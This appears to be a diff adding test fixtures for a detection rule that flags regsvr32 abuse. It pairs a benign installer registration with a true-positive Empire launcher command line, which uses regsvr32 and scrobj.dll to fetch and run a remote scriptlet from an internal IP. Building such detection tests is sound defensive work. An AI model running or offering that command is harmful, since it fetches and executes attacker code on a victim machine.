@@ -1,0 +1,10 @@
+true_positives:
+  - description: Empire regsvr32 launcher (OTRF dataset command line)
+    event:
+      Image: C:\Windows\System32\regsvr32.exe
+      CommandLine: '"C:\windows\system32\regsvr32.exe" /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll'
+true_negatives:
+  - description: Silent DLL registration by an installer
+    event:
+      Image: C:\Windows\System32\regsvr32.exe
+      CommandLine: regsvr32.exe /s "C:\Program Files\Vendor\plugin.dll"
